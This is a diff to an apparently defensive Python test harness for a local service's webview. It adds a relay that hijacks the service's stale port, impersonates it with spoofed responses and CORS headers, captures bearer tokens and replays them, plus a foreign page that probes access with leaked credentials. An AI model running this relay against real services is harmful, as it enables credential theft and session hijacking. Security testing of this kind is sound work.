@@ -447,13 +447,14 @@ def part_fake_server(sock_path, seconds):
     out({"fake_server_accepted": n})
 
 
-def part_stale_port_relay(old_port, target_file, seconds):
-    """Run as ANOTHER user after the service restarted: hold the service's OLD web port, capture whatever a
-    still-running webview sends there, answer 502 (so the page re-learns its port over the shell's socket), and
-    once the new port is known replay every captured credential to the real service with Host and Origin
-    rewritten as a relay may. Reports counts and the replay statuses, never the values."""
-    t0, ls, bind_errors = time.time(), None, 0
-    while time.time() - t0 < 90:              # as an attacker would: keep trying until the old port is free
+def part_stale_port_relay(old_port, target_file, max_seconds):
+    """Run as ANOTHER user while the service is stopped: take the service's OLD web port as soon as the kernel lets
+    anyone bind it, impersonate the service (HTTP 200 with spoofed JSON and an ACAO for the webview origin, as a
+    real attacker would), and capture whatever credential the still-open webview sends. Prints a marker on the
+    first capture. Once the driver writes the new port to <target_file>, replay every captured credential to the
+    real service with Host and Origin set as a relay may, and report counts and statuses (never the values)."""
+    t0, ls, refused = time.time(), None, 0
+    while time.time() - t0 < 120:
         s_ = socket.socket()
         s_.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
         try:
@@ -461,19 +462,25 @@ def part_stale_port_relay(old_port, target_file, seconds):
             ls = s_
             break
         except OSError:
-            bind_errors += 1
+            refused += 1
             s_.close()
             time.sleep(0.2)
-    bind_after = round(time.time() - t0, 1)
+    bound_after = round(time.time() - t0, 1)
     if ls is None:
-        out({"relay_uid": os.getuid(), "old_port": old_port, "bound": False, "bind_attempts": bind_errors,
+        out({"relay_uid": os.getuid(), "old_port": old_port, "bound": False, "bind_attempts_refused": refused,
              "connections": 0, "distinct_credentials_captured": 0, "new_port": None, "replay_statuses": []})
         return
     ls.listen(16)
-    ls.settimeout(1.0)
-    print(json.dumps({"relay_on_old_port": old_port, "uid": os.getuid(), "bound_after_s": bind_after}), flush=True)
-    captured, conns, end = [], 0, time.time() + seconds
+    ls.settimeout(0.5)
+    print(json.dumps({"relay_on_old_port": old_port, "uid": os.getuid(), "bound_after_s": bound_after}), flush=True)
+    spoof = json.dumps({"runtime": "spoofed", "epoch": "spoofed", "bearer_id": "spoofed"}).encode()
+    captured, conns, new_port, end = [], 0, None, time.time() + max_seconds
     while time.time() < end:
+        try:
+            new_port = int(open(target_file).read().strip())
+            break
+        except (OSError, ValueError):
+            pass
         try:
             c, _ = ls.accept()
         except socket.timeout:
@@ -487,37 +494,38 @@ def part_stale_port_relay(old_port, target_file, seconds):
         auth = next((l.split(":", 1)[1].strip() for l in req.split("\r\n") if l.lower().startswith("authorization:")), None)
         if auth and auth not in captured:
             captured.append(auth)
+            if len(captured) == 1:
+                print(json.dumps({"captured_first_after_s": round(time.time() - t0, 1)}), flush=True)
+        method = req.split(" ", 1)[0] if req else ""
+        hdr = (b"HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nAccess-Control-Allow-Origin: clipper://localhost\r\n"
+               b"Access-Control-Allow-Headers: Authorization, Content-Type\r\nAccess-Control-Allow-Methods: GET, POST\r\n"
+               b"Connection: close\r\n")
+        body = b"" if method == "OPTIONS" else spoof
         try:
-            c.sendall(b"HTTP/1.1 502 Bad Gateway\r\nContent-Length: 0\r\nAccess-Control-Allow-Origin: clipper://localhost\r\nConnection: close\r\n\r\n")
+            c.sendall(hdr + b"Content-Length: " + str(len(body)).encode() + b"\r\n\r\n" + body)
         except OSError:
             pass
         c.close()
     ls.close()
-    replays, new_port = [], None
-    for _ in range(120):                       # the driver writes the new port once the webview has re-learned it
-        try:
-            new_port = int(open(target_file).read().strip())
-            break
-        except (OSError, ValueError):
-            time.sleep(1)
+    replays = []
     for a in captured:
         if new_port:
             replays.append(http_req(new_port, "GET", "/v1/status", {"Authorization": a, "Origin": ORIGIN},
                                     host=f"127.0.0.1:{new_port}")[0])
-    out({"relay_uid": os.getuid(), "old_port": old_port, "bound": True, "bound_after_s": bind_after,
-         "bind_attempts_refused": bind_errors, "connections": conns, "distinct_credentials_captured": len(captured),
+    out({"relay_uid": os.getuid(), "old_port": old_port, "bound": True, "bound_after_s": bound_after,
+         "bind_attempts_refused": refused, "connections": conns, "distinct_credentials_captured": len(captured),
          "new_port": new_port, "replay_statuses": replays})
 
 
 FOREIGN_PAGE = """<!doctype html><html><head><meta charset="utf-8"><title>foreign</title></head><body><script>
 (async () => {
-  const q = new URLSearchParams(location.hash.slice(1)); const port = q.get("port"); const r = {origin: location.origin};
+  const q = await (await fetch("/params")).json(); const port = q.port; const r = {origin: location.origin};
   try { const x = await fetch(`http://127.0.0.1:${port}/v1/status`); r.plain_fetch = "readable: " + x.status; }
   catch (e) { r.plain_fetch = "blocked: " + e; }
-  try { const x = await fetch(`http://127.0.0.1:${port}/v1/status`, {headers: {Authorization: "Bearer " + q.get("bearer")}});
+  try { const x = await fetch(`http://127.0.0.1:${port}/v1/status`, {headers: {Authorization: "Bearer " + q.bearer}});
         r.fetch_with_leaked_bearer = "readable: " + x.status; } catch (e) { r.fetch_with_leaked_bearer = "blocked: " + e; }
   r.ws_with_leaked_ticket = await new Promise((res) => { const ws = new WebSocket(`ws://127.0.0.1:${port}/v1/stream?topic=status`,
-        ["clipper.v1", "ticket." + q.get("ticket")]); ws.onopen = () => res("OPENED"); ws.onerror = () => res("refused");
+        ["clipper.v1", "ticket." + q.ticket]); ws.onopen = () => res("OPENED"); ws.onerror = () => res("refused");
         setTimeout(() => res("timeout"), 5000); });
   await fetch("/report", {method: "POST", body: JSON.stringify(r)});
 })();
@@ -534,6 +542,11 @@ def part_foreign_page(seconds):
 
     class H(http.server.BaseHTTPRequestHandler):
         def do_GET(self):
+            if self.path == "/params":   # the leaked values, served to the page (not on any command line)
+                body = json.dumps({"port": b["port"], "bearer": b["bearer"], "ticket": tk}).encode()
+                self.send_response(200); self.send_header("Content-Type", "application/json"); self.end_headers()
+                self.wfile.write(body)
+                return
             self.send_response(200); self.send_header("Content-Type", "text/html"); self.end_headers()
             self.wfile.write(FOREIGN_PAGE.encode())
 
@@ -544,7 +557,7 @@ def part_foreign_page(seconds):
         def log_message(self, *a):
             pass
     srv = http.server.HTTPServer(("127.0.0.1", 0), H)
-    url = f"http://127.0.0.1:{srv.server_port}/#port={b['port']}&bearer={b['bearer']}&ticket={tk}"
+    url = f"http://127.0.0.1:{srv.server_port}/"
     fd = os.open(os.path.expanduser("~/check6/foreign-url.txt"), os.O_WRONLY | os.O_CREAT | os.O_TRUNC, 0o600)
     os.write(fd, url.encode())
     os.close(fd)
